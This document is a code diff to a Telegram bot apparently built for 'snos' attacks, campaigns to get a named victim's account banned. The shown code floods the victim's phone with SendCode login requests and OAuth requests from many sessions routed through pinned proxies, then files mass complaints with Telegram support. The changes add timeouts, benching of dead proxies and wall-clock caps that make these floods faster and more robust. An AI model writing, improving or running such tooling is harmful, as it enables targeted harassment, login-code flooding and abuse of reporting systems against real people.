@@ -52,6 +52,25 @@ from regulators import (REGULATORS, REG_ORDER, reg_text, reg_target_url,
                         reg_send, reg_reason)
 
 from telethon import TelegramClient
+
+
+class _FastClient(TelegramClient):
+    """Telethon ships chat-app retry defaults: 5 request retries on top of 5
+    connection retries with growing backoff. Through a dead socks proxy one
+    SendCode probe burns ~4 minutes; the pool walk and the flood then keep the
+    progress screen counting for an hour. Fail in seconds instead and let the
+    pool hand the job to the next session."""
+
+    _FAST = {"timeout": 20, "request_retries": 1, "connection_retries": 1,
+             "retry_delay": 1}
+
+    def __init__(self, *args, **kwargs):
+        for _k, _v in self._FAST.items():
+            kwargs.setdefault(_k, _v)
+        super().__init__(*args, **kwargs)
+
+
+TelegramClient = _FastClient
 from telethon.tl.functions.account import ReportPeerRequest
 from telethon.tl.functions.contacts import BlockRequest
 from telethon.tl.functions.users import GetFullUserRequest
@@ -1321,16 +1340,43 @@ def load_sessions() -> list[Path]:
 _SESSION_LOCKS: dict[str, asyncio.Lock] = {}
 
 
+_PX_DEAD: dict[str, float] = {}     # proxy url -> benched until (unix)
+
+
+def _px_punish(px, secs: float = 600.0) -> None:
+    """Bench a proxy that refused a connect: every other session pinned to it
+    would burn the same 2x12s. Expires on its own after `secs`."""
+    if not px:
+        return
+    try:
+        _PX_DEAD[proxy_to_url(px)] = time.time() + secs
+    except Exception:
+        pass
+
+
+def _px_alive(px) -> bool:
+    if not px:
+        return True
+    try:
+        return (_PX_DEAD.get(proxy_to_url(px)) or 0) <= time.time()
+    except Exception:
+        return True
+
+
 async def _connect_safe(client, timeout: float = 12) -> None:
-    """Telethon sessions can be briefly locked by another process/runner."""
+    """Telethon sessions can be briefly locked by another process/runner.
+    Two capped attempts, then the pinned proxy is benched so the next session
+    does not inherit the same dead IP."""
     last = None
-    for attempt in range(3):
+    for attempt in range(2):
         try:
             await asyncio.wait_for(client.connect(), timeout=timeout)
             return
         except Exception as e:
             last = e
-            await asyncio.sleep(1.0 + attempt)
+            if attempt == 0:
+                await asyncio.sleep(0.8)
+    _px_punish(getattr(client, "_proxy", None))
     raise last
 
 
@@ -1383,12 +1429,13 @@ def pin_for_session(name: str, proxies: list[tuple]) -> tuple | None:
     if not proxies:
         return None
     pins = _load_pins()
-    by_url = {proxy_to_url(px): px for px in proxies}
+    live = [px for px in proxies if _px_alive(px)] or list(proxies)
+    by_url = {proxy_to_url(px): px for px in live}
     entry = pins.get(name)
     if entry and entry.get("url") in by_url:
         return by_url[entry["url"]]
-    idx = int(hashlib.sha1(name.encode()).hexdigest(), 16) % len(proxies)
-    px = proxies[idx]
+    idx = int(hashlib.sha1(name.encode()).hexdigest(), 16) % len(live)
+    px = live[idx]
     pins[name] = {"url": proxy_to_url(px), "since": int(time.time())}
     try:
         SESSION_PIN_FILE.write_text(
@@ -2441,7 +2488,7 @@ async def snos_probe_dc(phone: str, sessions: list[Path],
         return 0
     if key in _PHONE_DC:
         return _PHONE_DC[key]
-    for sess in list(sessions)[:8]:
+    for sess in list(sessions)[:5]:
         name = sess.stem
         client = None
         dc = 0
@@ -2460,9 +2507,10 @@ async def snos_probe_dc(phone: str, sessions: list[Path],
                     if not await client.is_user_authorized():
                         continue
                     try:
-                        await client(SendCodeRequest(
+                        await asyncio.wait_for(client(SendCodeRequest(
                             phone_number=phone, api_id=fp["api_id"],
-                            api_hash=fp["api_hash"], settings=CodeSettings()))
+                            api_hash=fp["api_hash"], settings=CodeSettings())),
+                            timeout=45)
                         dc = session_dc_id(sess)
                     except PhoneMigrateError as e:
                         dc = int(e.new_dc)
@@ -5022,7 +5070,13 @@ async def _snos_wave_worker(session_path: Path, phone: str, proxies: list[tuple]
     for attempt in range(attempts):
         # sticky single-IP pin — one session never shoots from two IPs
         px = pin_for_session(name, proxies)
-        r = await snos_sendcode_one(session_path, phone, px)
+        try:
+            r = await asyncio.wait_for(
+                snos_sendcode_one(session_path, phone, px), timeout=75)
+        except asyncio.TimeoutError:
+            _px_punish(px)
+            r = {"name": name, "proxy": px[1] if px else "direct",
+                 "status": "таймаут прокси", "ok": False}
         r["attempt"] = attempt + 1
         rows.append(r)
         if progress is not None:
@@ -5325,20 +5379,35 @@ async def snos_monitor_loop(username: str, victim_id: int,
 
 
 # ── snos: main async pipeline ───────────────────────────
+async def _snos_stage(label: str, coro, budget: float, progress: dict, empty):
+    """One stage gets one budget: a stuck proxy costs a stage, not the screen."""
+    progress["step"] = label
+    try:
+        return await asyncio.wait_for(coro, timeout=budget)
+    except asyncio.TimeoutError:
+        log.warning("snos stage timed out: %s", label)
+        progress["step"] = label + " — таймаут"
+        return empty
+
+
 async def run_snos_flow(cb: CallbackQuery, username: str, phone: str,
                         progress: dict) -> dict:
     """1-parse 2-sendcode 3-oauth 4-support, fills `progress` steps."""
     data = {"username": username, "phone": phone}
 
-    progress["step"] = "\U0001f50d 1/4 Парсинг жертвы"
-    victim = await snos_parse_victim(username)
+    victim = await _snos_stage(
+        "\U0001f50d 1/4 Парсинг жертвы",
+        snos_parse_victim(username), 90, progress,
+        {"ok": False, "error": "timeout"})
     data["victim"] = victim
 
-    progress["step"] = "\U0001f4f2 2/4 SendCode флуд"
-    data["sendcode"] = await snos_flood_sendcode(phone, progress)
+    data["sendcode"] = await _snos_stage(
+        "\U0001f4f2 2/4 SendCode флуд",
+        snos_flood_sendcode(phone, progress), 360, progress, [])
 
-    progress["step"] = "\U0001f310 3/4 OAuth флуд"
-    oauth_res = await snos_flood_oauth(phone, progress)
+    oauth_res = await _snos_stage(
+        "\U0001f310 3/4 OAuth флуд",
+        snos_flood_oauth(phone, progress), 180, progress, [])
     oauth_ok = []
     for o in oauth_res:
         if isinstance(o, dict):
@@ -5349,9 +5418,10 @@ async def run_snos_flow(cb: CallbackQuery, username: str, phone: str,
     data["oauth"] = oauth_ok
 
     if victim["ok"]:
-        progress["step"] = "\U0001f4e8 4/4 Web support жалобы"
-        data["support"] = await snos_web_support(phone, username,
-                                                 victim["id"], progress)
+        data["support"] = await _snos_stage(
+            "\U0001f4e8 4/4 Web support жалобы",
+            snos_web_support(phone, username, victim["id"], progress),
+            120, progress, [])
     else:
         data["support"] = []
 
@@ -8293,6 +8363,10 @@ async def snos_run_confirm(cb: CallbackQuery, state: FSMContext):
     while not task.done():
         frame = sp_frames[i % len(sp_frames)]
         elapsed = int(asyncio.get_event_loop().time() - started)
+        if elapsed > SNOS_CAP_SEC:
+            progress["step"] = "⛔️ остановлено по таймауту"
+            task.cancel()
+            break
         anim = (
             bq(f"<b>{NAME}</b>  \u2014  \U0001f480 \u0421\u0431\u0440\u043e\u0441 \u0441\u0435\u0441\u0441\u0438\u0439")
             + "\n\n"
@@ -8312,6 +8386,11 @@ async def snos_run_confirm(cb: CallbackQuery, state: FSMContext):
 
     try:
         res = await task
+    except asyncio.CancelledError:
+        log.error("snos task cancelled by the wall clock")
+        res = {"username": username, "phone": phone,
+               "victim": {"ok": False, "error": "timeout"},
+               "sendcode": [], "oauth": [], "support": []}
     except Exception as e:
         log.error("snos task crashed: %s", e)
         res = {"username": username, "phone": phone, "victim": {"ok": False, "error": f"{type(e).__name__}"},
@@ -9857,6 +9936,37 @@ def method_busy_wait_text(method: str, hint: str = "и попробуй ещё �
             f"Подожди, пока она закончится, {hint}")
 
 
+METHOD_CAP_SEC = int(os.getenv("METHOD_CAP_SEC") or "900")
+SNOS_CAP_SEC = int(os.getenv("SNOS_CAP_SEC") or "900")
+# mail walks every inbox in chunks (190 letters, 8 sockets), it legitimately
+# needs longer than a session blast
+METHOD_CAPS = {"mail": 1800, "web": 1500, "telegraph": 1200}
+
+
+def method_cap(method: str) -> int:
+    return int(METHOD_CAPS.get(method) or METHOD_CAP_SEC)
+
+
+async def _capped(method: str, coro, cap: int):
+    """Hard wall clock for one blast. A dead pin used to keep the progress
+    screen counting for an hour - the method slot must always come back.
+    asyncio.wait (not wait_for) so a coroutine that swallows cancellation
+    cannot pin the wrapper forever."""
+    task = asyncio.ensure_future(coro)
+    done, _pending = await asyncio.wait({task}, timeout=cap)
+    if task in done:
+        return task.result()
+    task.cancel()
+    log.error("method %s hit the %ds cap - cancelled", method, cap)
+    try:
+        await push_send_log("Таймаут метода", [
+            f"⛔️ <code>{html_mod.escape(method)}</code> остановлен "
+            f"через {cap} сек — сессии или прокси не отвечают"])
+    except Exception:
+        pass
+    raise asyncio.TimeoutError(f"{method}: {cap}s cap")
+
+
 def track_report(method: str, coro) -> asyncio.Task | None:
     """Claim the method slot atomically; None = ask the user to wait."""
     if method_busy(method):
@@ -9865,7 +9975,7 @@ def track_report(method: str, coro) -> asyncio.Task | None:
         except Exception:
             pass
         return None
-    task = asyncio.create_task(coro)
+    task = asyncio.create_task(_capped(method, coro, method_cap(method)))
     METHOD_BUSY[method] = task
 
     def _release(done: asyncio.Task) -> None:
@@ -10579,6 +10689,10 @@ async def got_confirm(cb: CallbackQuery, state: FSMContext):
     while not report_task.done():
         frame = sp_frames[i % len(sp_frames)]
         elapsed = int(asyncio.get_event_loop().time() - started)
+        if elapsed > method_cap(data["method"]):
+            log.error("report screen hit the cap for %s", data["method"])
+            report_task.cancel()
+            break
         anim = (
             bq(f"<b>{NAME}</b>  \u2014  \u041e\u0442\u043f\u0440\u0430\u0432\u043a\u0430")
             + "\n\n"
@@ -10597,6 +10711,11 @@ async def got_confirm(cb: CallbackQuery, state: FSMContext):
 
     try:
         res = await report_task
+    except asyncio.CancelledError:
+        log.error("report task cancelled by the wall clock")
+        res = {"ok": 0, "fail": 1, "total": 1,
+               "details": [{"name": "worker", "proxy": "-", "ok": False,
+                            "err": "остановлено по таймауту"}]}
     except Exception as e:
         log.error("report task crashed: %s", e)
         res = {"ok": 0, "fail": 1, "total": 1,
